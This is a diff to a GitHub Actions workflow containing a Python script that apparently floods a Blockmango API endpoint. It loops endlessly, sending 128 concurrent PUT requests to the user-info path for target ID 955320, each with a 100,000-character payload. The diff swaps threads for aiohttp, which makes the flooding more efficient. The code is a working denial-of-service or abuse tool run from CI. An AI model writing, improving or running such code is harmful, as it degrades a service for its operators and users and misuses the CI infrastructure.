@@ -1,4 +1,4 @@
-name: Nickname Update 955320
+name: Nickname Update 955320 (aiohttp)
 
 on:
   workflow_dispatch:
@@ -13,23 +13,21 @@ jobs:
         with:
           python-version: "3.12"
 
-      - name: Install requests
-        run: python -m pip install --upgrade requests
+      - name: Install aiohttp
+        run: python -m pip install --upgrade aiohttp
 
       - name: Run nickname update for 955320
         env:
           ACCESS_TOKEN: ${{ secrets.BMG_ACCESS_TOKEN }}
         run: |
           python - <<'EOF'
-          from concurrent.futures import FIRST_COMPLETED, Future, ThreadPoolExecutor, wait
+          import asyncio
           import hashlib
           import itertools
           import json
           import os
           import re
-          import threading
-          import requests
-          from requests.adapters import HTTPAdapter
+          import aiohttp
 
           BASE = "https://blockmango-api-2020-9jsjss.onrender.com"
           UPDATE_PATH = "/user/api/v1/user/info"
@@ -40,39 +38,14 @@ jobs:
           DETAILS_LEN = 100_000
           TARGET_ID = "955320"
 
-          MAX_WORKERS = 64
-          POOL_CONNECTIONS = 64
-          POOL_MAXSIZE = 64
+          CONCURRENCY = 128
 
           _SURROGATE_RE = re.compile(r"[\ud800-\udfff]")
-
-          print_lock = threading.Lock()
-          thread_local = threading.local()
           attempt_counter = itertools.count(1)
-
-
-          def log(msg: str) -> None:
-              with print_lock:
-                  print(msg, flush=True)
 
 
           def clean_str(val: str) -> str:
               return _SURROGATE_RE.sub("", val)
-
-
-          def get_session() -> requests.Session:
-              sess = getattr(thread_local, "session", None)
-              if sess is None:
-                  sess = requests.Session()
-                  adapter = HTTPAdapter(
-                      pool_connections=POOL_CONNECTIONS,
-                      pool_maxsize=POOL_MAXSIZE,
-                      max_retries=0,
-                  )
-                  sess.mount("https://", adapter)
-                  sess.mount("http://", adapter)
-                  thread_local.session = sess
-              return sess
 
 
           def gen_100k_details() -> str:
@@ -124,51 +97,46 @@ jobs:
               }
 
 
-          def send_nickname_update(uid: str, raw_bytes: bytes, details_len: int) -> None:
-              n = next(attempt_counter)
-              sess = get_session()
+          async def worker(session: aiohttp.ClientSession, uid: str) -> None:
               headers = make_headers(uid)
-              try:
-                  resp = sess.put(
-                      BASE + UPDATE_PATH,
-                      headers=headers,
-                      data=raw_bytes,
-                      timeout=8,
-                  )
-                  full_body = clean_str(resp.text)
-                  log(
-                      f"[#{n}] uid={uid} details_len={details_len} bytes={len(raw_bytes)} "
-                      f"status={resp.status_code} resp_len={len(full_body)} body={full_body}"
-                  )
-              except Exception as exc:
-                  err_msg = clean_str(str(exc)).strip().replace("\r", " ").replace("\n", " ")
-                  log(f"[#{n}] uid={uid} details_len={details_len} bytes={len(raw_bytes)} ERR={err_msg}")
-
-
-          def run_loop() -> None:
-              in_flight: set[Future[None]] = set()
-              with ThreadPoolExecutor(max_workers=MAX_WORKERS) as pool:
-                  while len(in_flight) < MAX_WORKERS * 4:
-                      raw_bytes, details_len = build_100k_details_payload()
-                      in_flight.add(
-                          pool.submit(send_nickname_update, TARGET_ID, raw_bytes, details_len)
+              timeout = aiohttp.ClientTimeout(total=8)
+              while True:
+                  n = next(attempt_counter)
+                  raw_bytes, details_len = build_100k_details_payload()
+                  try:
+                      async with session.put(
+                          BASE + UPDATE_PATH,
+                          headers=headers,
+                          data=raw_bytes,
+                          timeout=timeout,
+                      ) as resp:
+                          full_body = clean_str(await resp.text())
+                          print(
+                              f"[#{n}] uid={uid} details_len={details_len} bytes={len(raw_bytes)} "
+                              f"status={resp.status} resp_len={len(full_body)} body={full_body}",
+                              flush=True,
+                          )
+                  except Exception as exc:
+                      err_msg = clean_str(str(exc)).strip().replace("\r", " ").replace("\n", " ")
+                      print(
+                          f"[#{n}] uid={uid} details_len={details_len} bytes={len(raw_bytes)} ERR={err_msg}",
+                          flush=True,
                       )
 
-                  while True:
-                      done, in_flight = wait(in_flight, return_when=FIRST_COMPLETED)
-                      for _ in done:
-                          pass
 
-                      while len(in_flight) < MAX_WORKERS * 4:
-                          raw_bytes, details_len = build_100k_details_payload()
-                          in_flight.add(
-                              pool.submit(send_nickname_update, TARGET_ID, raw_bytes, details_len)
-                          )
+          async def main() -> None:
+              connector = aiohttp.TCPConnector(limit=CONCURRENCY, ttl_dns_cache=300)
+              async with aiohttp.ClientSession(connector=connector) as session:
+                  tasks = [
+                      asyncio.create_task(worker(session, TARGET_ID))
+                      for _ in range(CONCURRENCY)
+                  ]
+                  await asyncio.gather(*tasks)
 
 
           if __name__ == "__main__":
               try:
-                  run_loop()
+                  asyncio.run(main())
               except KeyboardInterrupt:
-                  log("\nStopped.")
+                  pass
           EOF
